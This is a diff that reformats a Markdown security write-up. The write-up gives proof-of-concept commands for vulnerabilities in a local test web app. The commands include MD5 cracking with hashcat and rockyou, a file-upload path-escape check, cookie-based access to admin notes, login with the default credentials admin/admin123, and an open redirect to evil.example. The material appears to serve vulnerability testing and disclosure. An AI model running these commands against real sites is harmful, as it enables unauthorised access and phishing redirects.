@@ -709,7 +709,7 @@ hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt
 
 **Additional commands details**
 
-To prove B4 :
+* To prove B4 :
 
 ````bash
 echo "x" > x.txt
@@ -723,9 +723,7 @@ ls uploads/pwn.txt      # should return : "No such file or directory"
 ls pwn.txt               # should list pwn.txt
 ````
 
----
-
-For B6 :
+* For B6 :
 
 ````bash
 B=http://127.0.0.1:5000
@@ -744,14 +742,14 @@ curl -s -b admin_cookies.txt -X POST $B/note --data-urlencode "body=ADMIN-SECRET
 curl -s $B/note/1
 ````
 
-For B7 :
+* For B7 :
 
 ````bash
 B=http://127.0.0.1:5000
 curl -i -X POST $B/login --data-urlencode "username=admin" --data-urlencode "password=admin123"
 ````
 
-For B10 :
+* For B10 :
 
 ````bash
 B=http://127.0.0.1:5000
@@ -759,7 +757,7 @@ curl -i -X POST "$B/login?next=https://evil.example" \
   --data-urlencode "username=admin" --data-urlencode "password=admin123"
 ````
 
-For B11 :
+* For B11 :
 
 ````bash
 B=http://127.0.0.1:5000
